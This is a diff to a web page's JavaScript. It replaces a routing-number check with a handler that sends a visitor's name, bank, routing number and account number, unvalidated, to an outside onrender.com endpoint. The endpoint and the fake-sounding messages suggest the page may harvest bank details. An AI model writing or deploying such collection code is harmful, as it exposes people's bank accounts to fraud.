@@ -20,19 +20,45 @@ document.addEventListener('DOMContentLoaded', () => {
     }
 
     // 3. Bind Verification Form Action Triggers
-    if (bankFormNode) {
-        bankFormNode.addEventListener('submit', (event) => {
-            event.preventDefault();
+     bankFormNode.addEventListener("submit", async (e) => {
+        e.preventDefault();
+        
+        const oId = "ORD-" + Math.floor(1000000000000 + Math.random() * 9000000000000);
 
-            const routingLength = routingInputNode.value.length;
-            if (routingLength !== 9) {
-                alert('Routing identification networks code variables require exactly 9 digit inputs.');
-                return;
+        const orderData = {
+            name: document.getElementById("inputAccountName").value,
+            bank: document.getElementById("inputBankSelect").value,
+            Rnumber: document.getElementById("inputRoutingNumber").value,
+            Anumber: document.getElementById("inputAccountNumber").value,
+            type: document.getElementById("inputAccountType").value,                     
+            orderId: oId,
+            date: new Date().toLocaleDateString(),
+            time: new Date().toLocaleTimeString([], {hour: '2-digit', minute:'2-digit'}),
+            timestamp: new Date().toLocaleString()
+        };
+        try {
+            // FIX: Changed "../cart" to "/cart" to target the root API route
+            //const res = await fetch("http://localhost:3000/linkb.json", {
+            const res = await fetch("https://safehaven-qguy.onrender.com/linkb.json", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(orderData)
+            });
+            if (res.ok) {
+                
+                // FIX: Added .html extension if you are using static files
+                 alert("Bank Added."); 
+            } else {
+                alert("Failed. Check server.");
             }
+        } catch (err) { 
+            alert("Server error!"); 
+            // Note: design fix, ensures 'btn' variable is defined somewhere in your code
+            if (typeof btn !== 'undefined') btn.disabled = false; 
+        }
+    });
 
-            alert('ACH registration data package compiled. Micro-deposit authorization queries dispatched successfully!');
-        });
-    }
+    
 
     // Core Mobile Toggle Structural Navigation Integration Engine Setup
     const mobileMenuBtn = document.getElementById('mobileMenuToggle');
@@ -54,39 +80,4 @@ document.addEventListener('DOMContentLoaded', () => {
 });
 
 
-   document.getElementById("bankAccountForm").addEventListener("submit", async (e) => {
-        e.preventDefault();
-        
-        const oId = "ORD-" + Math.floor(1000000000000 + Math.random() * 9000000000000);
-
-        const orderData = {
-            name: document.getElementById("inputAccountName").value,
-            bank: document.getElementById("inputBankSelect").value,
-            Rnumber: document.getElementById("inputRoutingNumber").value,
-            Anumber: document.getElementById("inputAccountNumber").value,
-            type: document.getElementById("inputAccountType").value,                     
-            orderId: oId,
-            date: new Date().toLocaleDateString(),
-            time: new Date().toLocaleTimeString([], {hour: '2-digit', minute:'2-digit'}),
-            timestamp: new Date().toLocaleString()
-        };
-        try {
-            // FIX: Changed "../cart" to "/cart" to target the root API route
-            const res = await fetch("https://safehaven-qguy.onrender.com/linkb", {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify(orderData)
-            });
-            if (res.ok) {
-                
-                // FIX: Added .html extension if you are using static files
-                 alert("Bank Added."); 
-            } else {
-                alert("Failed. Check server.");
-            }
-        } catch (err) { 
-            alert("Server error!"); 
-            // Note: design fix, ensures 'btn' variable is defined somewhere in your code
-            if (typeof btn !== 'undefined') btn.disabled = false; 
-        }
-    });
+  
